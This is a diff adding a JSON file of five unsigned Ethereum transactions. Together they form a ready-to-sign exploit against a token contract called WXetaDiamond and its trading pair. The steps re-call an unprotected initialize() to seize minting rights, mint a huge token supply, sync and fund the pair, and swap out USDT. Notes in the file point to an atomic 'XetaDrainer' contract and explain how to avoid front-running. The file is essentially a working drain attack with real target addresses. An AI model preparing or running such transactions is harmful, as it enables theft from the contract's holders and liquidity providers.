@@ -1,0 +1,52 @@
+{
+ "chain_id": 1,
+ "chain": "Ethereum",
+ "note": "Unsigned reference steps for the direct-call path. Preferred execution is the atomic constructor contract XetaDrainer deployed by broadcast/script/XetaExploit.s.sol (one tx, ~340,462 gas at pin estimate). Calldata for mint recipient and swap recipient encodes placeholder 0x000000000000000000000000000000000000dEaD; replace with the attacker address. Never store a private key in this file.",
+ "steps": [
+  {
+   "step": 1,
+   "description": "initialize(type(uint256).max) on WXetaDiamond; missing s.initialized=true allows repeated call, sets WXETAStorage owner/authorized[caller]=true and maxSupply=max",
+   "chainId": 1,
+   "from": "<ATTACKER_ADDRESS>",
+   "to": "0xf9670d8720b8b2150c380452328a53D243A3cbf2",
+   "value": "0x0",
+   "data": "0xfe4b84dfffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff"
+  },
+  {
+   "step": 2,
+   "description": "mint(attacker, 1e30 wei WXETA) using newly granted authorized status; calldata encodes placeholder 0x...dEaD instead of attacker address",
+   "chainId": 1,
+   "from": "<ATTACKER_ADDRESS>",
+   "to": "0xf9670d8720b8b2150c380452328a53D243A3cbf2",
+   "value": "0x0",
+   "data": "0x40c10f19000000000000000000000000000000000000000000000000000000000000dead000000000000000000000000000000000000000c9f2c9cd04674edea40000000"
+  },
+  {
+   "step": 3,
+   "description": "pair.sync(): reset stale reserve1 from 282,845,800,487,836,574,098,610,623,557,445 to actual WXETA balance 37,286,211.329561673435415 WXETA",
+   "chainId": 1,
+   "from": "<ATTACKER_ADDRESS>",
+   "to": "0x36f650cE22C00308c0DE01915a7d86e8EB2ACFCf",
+   "value": "0x0",
+   "data": "0xfff6cae9"
+  },
+  {
+   "step": 4,
+   "description": "WXETA.transfer(pair, 1e30)",
+   "chainId": 1,
+   "from": "<ATTACKER_ADDRESS>",
+   "to": "0xf9670d8720b8b2150c380452328a53D243A3cbf2",
+   "value": "0x0",
+   "data": "0xa9059cbb00000000000000000000000036f650ce22c00308c0de01915a7d86e8eb2acfcf000000000000000000000000000000000000000c9f2c9cd04674edea40000000"
+  },
+  {
+   "step": 5,
+   "description": "pair.swap(35430, 0, attacker, \"\") sends 0.035430 USDT to attacker, leaving 2 raw USDT; amountOut should be recomputed from live post-sync reserves. calldata encodes placeholder 0x...dEaD for recipient. Steps 3-5 must be atomic (use deployed XetaDrainer) or a searcher can call swap on the donated WXETA.",
+   "chainId": 1,
+   "from": "<ATTACKER_ADDRESS>",
+   "to": "0x36f650cE22C00308c0DE01915a7d86e8EB2ACFCf",
+   "value": "0x0",
+   "data": "0x022c0d9f0000000000000000000000000000000000000000000000000000000000008a660000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000dead00000000000000000000000000000000000000000000000000000000000000800000000000000000000000000000000000000000000000000000000000000000"
+  }
+ ]
+}
